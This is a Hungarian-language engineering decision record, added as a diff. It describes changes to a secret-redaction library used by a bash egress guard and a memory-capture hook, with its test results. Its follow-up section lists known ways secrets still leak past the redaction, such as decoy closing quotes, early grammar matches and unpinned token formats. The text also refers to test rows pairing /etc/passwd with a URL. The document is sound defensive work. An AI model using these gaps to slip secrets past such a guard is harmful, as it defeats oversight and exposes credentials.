+képest (a develop egress hookjának egyáltalán nincs szabálya erre a családra, tehát a develop
+MINDIG teljes láthatóságot ad) -- a `|`/`)` esetek a próbákban csak VÉLETLENÜL voltak biztonságosak
+(a ragasztott szó hossza miatt futottak bele egy szóközbe a farok előtt, nem szerkezeti okból).
+Javítás: az egress variáns bare ágának karakterosztálya kiegészítve `|()<>`-vel (a capture
+variáns bare ága ÉRINTETLEN marad, mert ugyanez a rés MÁR a developon is megvan, a byte-azonosság
+ezt is megköveteli).
+
+**Implementáció:** `secret_redact_lib.py` -- `_generic_kv_pattern(whitespace_free)` épít egy
+variánst; `_patterns_before_auth_param_list(variant)` cseréli be a 2. indexet
+(`_GENERIC_KV_EGRESS_PAT` / `_GENERIC_KV_CAPTURE_PAT`); `_PATTERNS_BEFORE_AUTH_PARAM_LIST_EGRESS`
+/ `_CAPTURE` és `SECRET_PATTERNS_EGRESS` / `_CAPTURE` modulszintű, egyszer épülő lista mindkét
+hookhoz; `redact(text, placeholder, variant)` -- a `variant` KÖTELEZŐ paraméter, nincs
+alapérték, minden hívóhelyen explicit (`bash-egress-guard.py`: `"egress"`,
+`activity_memory_capture.py`: `"capture"`). A `_REDACT_PATTERNS`/`_SECRET_PATTERNS` modulváltozók
+a saját variánsukra mutatnak, a selftestek drift-ellenőrzése is erre lett igazítva.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 196/196 zöld (volt 193, +3: a C-1
+szóköz-kezdetű 3 sor, mínusz a kör 11 lookahead-pinek törölve, a differenciál-ciklus és a két
+mutáció-killcheck nettó +3-at ad); `bash-egress-guard.selftest.py` 165 eset + 81
+property-assertion zöld (volt 80, +1: a glue-sor-csoport, a bare-arm metachar mutáció-killcheck
+és a develop-differenciál nettó +1); `npx tsc --noEmit` tiszta. Timing: 3 próba 80-170 KB
+bemeneten 26-52 ms, nincs ReDoS-regresszió. Mutáció-bizonyíték a VALÓS forrásfájlon: az egress
+variáns visszaállítva a kör 11 lookahead-alakra (a bare-arm bővítés is visszaáll vele egyben) --
+a B-1f ragasztó-sorok és a bare-arm kontroll PIROSRA fordul a bash-egress-guard.selftest.py-n
+(7 lelet, megfigyelve), majd `cp`-vel byte-azonosan visszaállítva, `diff -q` üres, újra ZÖLD a
+pontos számokkal mindkét selftesten. Differenciál mindkét hookban: egress -- az F-1/glue sorok
+`/etc/passwd`+URL+`/dev/null` látható marad, pontosan mint a develop valós
+`bash-egress-guard.py`-ja (git show + exec, saját `_redact` hívással, nem csak prózában
+állítva); capture -- az F-1 sorokon a kapott (develop, saját kód) és a mért (ez a branch) elnyelés
+MINDEN sorban/darabon egyezik (ugyanaz a bool mindkettőn), fetchelve és futtatva a develop valós
+`activity_memory_capture.py`-ját.
+
+**Follow-up (nem ez a kártya, MIKROB-DONTES 44041 saját listája):** egységes grammatika mindkét
+hookra (ha egyáltalán kívánt); a "decoy-closer" farok-sor (egy mesterkélt argumentum, ami saját
+záró idézőjelet ad a swallow-nak); L-2 és annak általánosítása (a grammatika-találat a token vége
+előtt zárul, fallback nem fut, 200/12000 fuzz-sor ezen a módon szivárog); L-3 (AWS4 pontosvesszős
+alternatíva pin nélkül, npm_/hf_ rossz-hosszúságú sorok, rpcclient -U szóközzel, 8192-es
+pontos-pozíciós vágás); a whitespace-érték-padló egységesítése mindkét hookban (ma hook-specifikus,
+lásd fent).
+
+**Ki döntött:** MikroB (MIKROB-DONTES 44041: 2. opció, hook-specifikus split, a grammatika-
+egyesítés feladása ezen a szabályon); cybersec (NO-GO 44040, B-1f + C-1 mérése, "no single
+grammar" mérés a hetedik egymást követő NO-GO után, eszkalálva a trade-off döntést MikroB-nak);
+backend (implementáció + a bare-arm metachar-rés saját mérése és javítása, ami a MIKROB-DONTES
+szövegén FELÜL, de a "no regression vs develop" bírói vonalán belül esik).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERSEC NO-GO 44040 (Supersedes: 44026);
+trusted-peer dispatch msg_id 30289 (MIKROB-DONTES 44041); scripts/hooks/secret_redact_lib.py,
+scripts/hooks/activity_memory_capture.py, scripts/hooks/bash-egress-guard.py,
+scripts/hooks/activity-memory-capture.selftest.py, scripts/hooks/bash-egress-guard.selftest.py.
